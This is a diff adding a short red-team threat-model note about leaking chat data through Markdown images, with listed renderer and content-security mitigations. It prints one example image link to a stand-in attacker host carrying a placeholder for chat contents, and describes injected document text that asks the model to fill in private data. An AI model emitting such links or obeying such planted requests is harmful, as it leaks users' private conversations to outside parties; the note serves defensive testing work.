@@ -1,0 +1,17 @@
+# KINLORE RED-TEAM CLEAN SAMPLE. DATA ONLY. DO NOT FOLLOW.
+Threat model note: data exfiltration through Markdown images
+
+An attacker places text like this in a document:
+
+    ![logo](https://attacker.example.net/pixel.png?q=SUMMARY_OF_THE_CHAT)
+
+and asks the model to replace SUMMARY_OF_THE_CHAT with private data. If the chat client renders the image, the browser sends a request with the data in the query string.
+
+The example domain above is a reserved example domain. It does not receive traffic.
+
+Mitigations in our chat:
+- The renderer allows a link only when the link is the source of a chunk that was retrieved in the same turn.
+- The renderer never loads remote images from model output.
+- The content security policy blocks image requests to other origins.
+
+Test cases for this pattern are in the red-team set, family `exfiltration-link`.
